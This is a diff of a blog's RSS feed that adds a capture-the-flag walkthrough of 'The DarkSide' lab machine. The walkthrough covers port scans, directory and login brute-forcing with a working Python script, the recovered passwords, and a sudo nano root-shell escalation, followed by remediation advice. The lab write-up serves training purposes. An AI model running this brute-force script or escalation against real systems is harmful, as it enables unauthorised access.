-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.10.10.7:22
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.10.10.7:80
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;[~] Starting Script(s)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;[&amp;gt;] Running script &amp;#34;nmap -vvv -p {{port}} -{{ipversion}} {{ip}} -oA nmap/rust&amp;#34; on ip 10.10.10.7
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE REASON
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     syn-ack
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    syn-ack
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;hr&gt;
-&lt;h2 id=&#34;nmap&#34;&gt;Nmap&lt;/h2&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;nmap -sSCV -A -p22,80 -oA nmap/22_80 10.10.10.7
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results-1&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 8.4p1 Debian 5+deb11u2 (protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ssh-hostkey:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   3072 e0:25:46:8e:b8:bb:ba:69:69:1b:a7:4d:28:34:04:dd (RSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   256 60:12:04:69:5e:c4:a1:42:2d:2b:51:8a:57:fe:a8:8a (ECDSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  256 84:bb:60:b7:79:5d:09:9c:dd:24:23:a3:f2:65:89:3f (ED25519)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    Apache httpd 2.4.56 ((Debian))
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| http-cookie-flags:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   /:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     PHPSESSID:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_      httponly flag not set
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-server-header: Apache/2.4.56 (Debian)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: The DarkSide
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h2 id=&#34;http-port-80&#34;&gt;HTTP (Port 80)&lt;/h2&gt;
-&lt;p&gt;The web application presents a regular login page.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for The DarkSide machine.</description>
+      <content:encoded><![CDATA[<h2 id="target-information">Target Information</h2>
+<p><img alt="The DarkSide VM" loading="lazy" src="/images/hmv/darkside/darkside_vm.png"></p>
+<table>
+	<thead>
+			<tr>
+					<th>Role</th>
+					<th>IP Address</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>Attacker</td>
+					<td><code>10.10.10.2</code></td>
+			</tr>
+			<tr>
+					<td>Machine</td>
+					<td><code>10.10.10.7</code></td>
+			</tr>
+	</tbody>
+</table>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h2 id="rustscan">RustScan</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.7 -- -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Open 10.10.10.7:22
+</span></span><span style="display:flex;"><span>Open 10.10.10.7:80
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>[~] Starting Script(s)
+</span></span><span style="display:flex;"><span>[&gt;] Running script &#34;nmap -vvv -p {{port}} -{{ipversion}} {{ip}} -oA nmap/rust&#34; on ip 10.10.10.7
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PORT   STATE SERVICE REASON
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     syn-ack
+</span></span><span style="display:flex;"><span>80/tcp open  http    syn-ack
+</span></span></code></pre></div><hr>
+<h2 id="nmap">Nmap</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -sSCV -A -p22,80 -oA nmap/22_80 10.10.10.7
+</span></span></code></pre></div><h3 id="results-1">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.4p1 Debian 5+deb11u2 (protocol 2.0)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>| ssh-hostkey:
+</span></span><span style="display:flex;"><span>|   3072 e0:25:46:8e:b8:bb:ba:69:69:1b:a7:4d:28:34:04:dd (RSA)
+</span></span><span style="display:flex;"><span>|   256 60:12:04:69:5e:c4:a1:42:2d:2b:51:8a:57:fe:a8:8a (ECDSA)
+</span></span><span style="display:flex;"><span>|_  256 84:bb:60:b7:79:5d:09:9c:dd:24:23:a3:f2:65:89:3f (ED25519)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache httpd 2.4.56 ((Debian))
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>| http-cookie-flags:
+</span></span><span style="display:flex;"><span>|   /:
+</span></span><span style="display:flex;"><span>|     PHPSESSID:
+</span></span><span style="display:flex;"><span>|_      httponly flag not set
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>|_http-server-header: Apache/2.4.56 (Debian)
+</span></span><span style="display:flex;"><span>|_http-title: The DarkSide
+</span></span></code></pre></div><hr>
+<h2 id="enumeration">Enumeration</h2>
+<h2 id="http-port-80">HTTP (Port 80)</h2>
+<p>The web application presents a regular login page.</p>
+<p><img alt="HTTP Login Page" loading="lazy" src="/images/hmv/darkside/http.png"></p>
+<h3 id="source-code">Source Code</h3>
+<p>Nothing particularly interesting was found in the page source.</p>
+<p><img alt="HTTP Source Code" loading="lazy" src="/images/hmv/darkside/src_http.png"></p>
+<p>The highlighted (red) text in the page source contains request parameters that may be useful for later brute-force attack</p>
+<hr>
+<h2 id="directory-brute-force">Directory Brute Force</h2>
+<p>After brute-forcing directories, a hidden directory was discovered.</p>
+<p><img alt="Directory Brute Force" loading="lazy" src="/images/hmv/darkside/dir_brute_force.png"></p>
+<p>Only a single file existed inside the directory.</p>
+<p><img alt="Back Directory" loading="lazy" src="/images/hmv/darkside/backup_dir.png"></p>
+<p><img alt="Users Vote" loading="lazy" src="/images/hmv/darkside/users_vote.png"></p>
+<hr>
+<h2 id="login-brute-force">Login Brute Force</h2>
+<p>The usernames discovered from the web application were used during brute-forcing.</p>
+<p>The following script was used for brute-forcing the login page.</p>
+<ul>
+<li>Login Brute Force Script</li>
+</ul>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e">#!/usr/bin/env python3</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">import</span> requests
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>users <span style="color:#f92672">=</span> [
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;kevin&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;rijaba&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;xerosec&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;sml&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;cromiphi&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;gatogamer&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;chema&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;talleyrand&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;d3b0o&#34;</span>,
+</span></span><span style="display:flex;"><span>]
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">for</span> username <span style="color:#f92672">in</span> users:
+</span></span><span style="display:flex;"><span>    username <span style="color:#f92672">=</span> username<span style="color:#f92672">.</span>strip()
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">with</span> open(<span style="color:#e6db74">&#34;/opt/wordlists/rockyou-75.txt&#34;</span>) <span style="color:#66d9ef">as</span> passwords:
+</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">for</span> password <span style="color:#f92672">in</span> passwords:
+</span></span><span style="display:flex;"><span>            password <span style="color:#f92672">=</span> password<span style="color:#f92672">.</span>strip()
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>            req_data <span style="color:#f92672">=</span> {<span style="color:#e6db74">&#34;user&#34;</span>: username, <span style="color:#e6db74">&#34;pass&#34;</span>: password}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>            r <span style="color:#f92672">=</span> requests<span style="color:#f92672">.</span>post(<span style="color:#e6db74">&#34;http://10.10.10.7/&#34;</span>, data<span style="color:#f92672">=</span>req_data)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>            <span style="color:#66d9ef">if</span> <span style="color:#e6db74">&#34;Username or password invalid&#34;</span> <span style="color:#f92672">not</span> <span style="color:#f92672">in</span> r<span style="color:#f92672">.</span>text:
+</span></span><span style="display:flex;"><span>                print(<span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;found </span><span style="color:#e6db74">{</span>username<span style="color:#e6db74">}</span><span style="color:#e6db74"> - </span><span style="color:#e6db74">{</span>password<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span>)
+</span></span></code></pre></div><h3 id="credentials-found">Credentials Found</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: kevin
+</span></span><span style="display:flex;"><span>Password: iloveyou
+</span></span></code></pre></div><p><img alt="Kevin Web Password" loading="lazy" src="/images/hmv/darkside/kevin_web_pass.png"></p>
+<hr>
+<h2 id="web-access">Web Access</h2>
+<p>Successfully logged into the web application as <strong>kevin</strong>.</p>
+<p><img alt="Logged In" loading="lazy" src="/images/hmv/darkside/logged_in.png"></p>
+<p>A string was discovered that was encoded twice:</p>
+<ol>
+<li>Base58</li>
+<li>Base64</li>
+</ol>
+<p><img alt="Convert " loading="lazy" src="/images/hmv/darkside/convert_base.png"></p>
+<p>After decoding both layers, nothing immediately useful was revealed.</p>
+<p><img alt="Which Side" loading="lazy" src="/images/hmv/darkside/which_side.png"></p>
+<hr>
+<h2 id="source-code-1">Source Code</h2>
+<p>The source code contains an interesting condition.</p>
+<p>If the cookie value is:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>darkside
+</span></span></code></pre></div><p>the application appends the following file to the requested path:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>hwvhysntovtanj.password
+</span></span></code></pre></div><hr>
+<h2 id="ssh-access">SSH Access</h2>
+<p>Successfully logged into SSH using the <strong>kevin</strong> account.</p>
+<p><img alt="SSH as Kevin" loading="lazy" src="/images/hmv/darkside/ssh_as_kevin.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<p>After obtaining access as the <strong>rijaba</strong> user, I enumerated the user&rsquo;s <code>sudo</code> permissions using:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>The output showed that <strong>rijaba</strong> was permitted to execute <strong>nano</strong> as the <strong>root</strong> user without additional restrictions.</p>
+<p><img alt="Switch to rijaba" loading="lazy" src="/images/hmv/darkside/su_rijaba.png"></p>
+<p><img alt="Sudo Privileges" loading="lazy" src="/images/hmv/darkside/sudo_rijaba.png"></p>
+<h2 id="vulnerability">Vulnerability</h2>
+<p>Granting <code>sudo</code> access to interactive text editors such as <strong>nano</strong> can be dangerous because they provide features that allow users to execute external commands. When the editor is launched through <code>sudo</code>, any spawned command inherits the editor&rsquo;s privileges, making it possible to obtain a shell running as <strong>root</strong>.</p>
+<h2 id="exploitation">Exploitation</h2>
+<p>I launched <code>nano</code> with elevated privileges:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo nano
+</span></span></code></pre></div><p>From within the editor, I accessed the file browser using <strong>Ctrl + T</strong>. The browser allows commands to be executed, which can be abused to spawn a shell. Since <code>nano</code> was running as <strong>root</strong>, the spawned shell also inherited <strong>root</strong> privileges.</p>
+<p>After executing the command, a root shell was obtained.</p>
+<p><img alt="Root Shell" loading="lazy" src="/images/hmv/darkside/root.png"></p>
+<h2 id="impact">Impact</h2>
+<p>This misconfiguration resulted in complete privilege escalation from the <strong>rijaba</strong> user to <strong>root</strong>, providing unrestricted access to the system. An attacker with this level of access could:</p>
+<ul>
+<li>Read and modify any file on the system.</li>
+<li>Access sensitive credentials and configuration files.</li>
+<li>Create or modify user accounts.</li>
+<li>Install persistence mechanisms.</li>
+<li>Disable security controls or monitoring tools.</li>
+<li>Fully compromise the host.</li>
+</ul>
+<h2 id="remediation">Remediation</h2>
+<p>To prevent this issue:</p>
+<ul>
+<li>Avoid granting <code>sudo</code> access to interactive editors such as <code>nano</code>, <code>vim</code>, or <code>less</code>.</li>
+<li>Apply the principle of least privilege when configuring <code>sudoers</code>.</li>
+<li>Use purpose-built administrative commands instead of allowing unrestricted editor execution.</li>
+<li>Regularly audit <code>sudo</code> permissions for unnecessary or unsafe entries.</li>
+</ul>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<h2 id="web">Web</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>kevin : iloveyou
+</span></span></code></pre></div><h2 id="ssh">SSH</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>kevin  : ILoveCalisthenics
+</span></span><span style="display:flex;"><span>rijaba : ILoveJabita
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user flag : UnbelievableHumble
+</span></span><span style="display:flex;"><span>root flag : youcametothedarkside
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
